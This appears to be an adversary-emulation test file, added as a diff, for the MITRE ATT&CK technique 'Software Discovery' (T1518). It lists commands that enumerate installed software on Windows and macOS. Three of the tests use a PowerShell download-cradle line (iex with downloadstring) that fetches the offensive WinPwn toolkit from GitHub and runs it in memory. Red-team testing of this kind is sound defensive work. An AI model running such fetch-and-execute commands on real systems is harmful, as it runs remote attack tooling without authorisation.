@@ -1,0 +1,43 @@
+{
+  "ID": "T1518",
+  "Title": "Software Discovery",
+  "Description": "Adversaries enumerate software installed on a system, such as browser versions, applications, or .NET binaries and services, to identify useful tools, vulnerabilities, or attack surface that can shape follow-on behavior.",
+  "atomic_tests": [
+    {
+      "title": "Find and Display Internet Explorer Browser Version",
+      "auto_generated_guid": "68981660-6670-47ee-a5fa-7e74806420a4",
+      "description": "Queries the registry to display the installed Internet Explorer service version.",
+      "command": "reg query \"HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Internet Explorer\" /v svcVersion\n"
+    },
+    {
+      "title": "Applications Installed",
+      "auto_generated_guid": "c49978f6-bd6e-4221-ad2c-9e3e30cc1e3b",
+      "description": "Queries the registry uninstall keys to list installed software names, versions, publishers, and install dates.",
+      "command": "Get-ItemProperty HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\* | Select-Object DisplayName, DisplayVersion, Publisher, InstallDate | Format-Table -Autosize\nGet-ItemProperty HKLM:\\Software\\Wow6432Node\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\* | Select-Object DisplayName, DisplayVersion, Publisher, InstallDate | Format-Table -Autosize\n"
+    },
+    {
+      "title": "Find and Display Safari Browser Version",
+      "auto_generated_guid": "103d6533-fd2a-4d08-976a-4a598565280f",
+      "description": "Uses PlistBuddy to read and display the installed Safari application's short version and build version from its Info.plist.",
+      "command": "/usr/libexec/PlistBuddy -c \"print :CFBundleShortVersionString\" /Applications/Safari.app/Contents/Info.plist\n/usr/libexec/PlistBuddy -c \"print :CFBundleVersion\" /Applications/Safari.app/Contents/Info.plist\n"
+    },
+    {
+      "title": "WinPwn - Dotnetsearch",
+      "auto_generated_guid": "7e79a1b6-519e-433c-ad55-3ff293667101",
+      "description": "Downloads and executes the WinPwn script in memory, then runs its Dotnetsearch function to search for .NET binaries on a share.",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nDotnetsearch -noninteractive -consoleoutput"
+    },
+    {
+      "title": "WinPwn - DotNet",
+      "auto_generated_guid": "10ba02d0-ab76-4f80-940d-451633f24c5b",
+      "description": "Downloads and executes the WinPwn script in memory, then runs its dotnet function to search for .NET service binaries on the system.",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\ndotnet -consoleoutput -noninteractive"
+    },
+    {
+      "title": "WinPwn - powerSQL",
+      "auto_generated_guid": "0bb64470-582a-4155-bde2-d6003a95ed34",
+      "description": "Downloads and executes the WinPwn script in memory, then runs its powerSQL function to perform PowerUpSQL checks.",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\npowerSQL -noninteractive -consoleoutput"
+    }
+  ]
+}
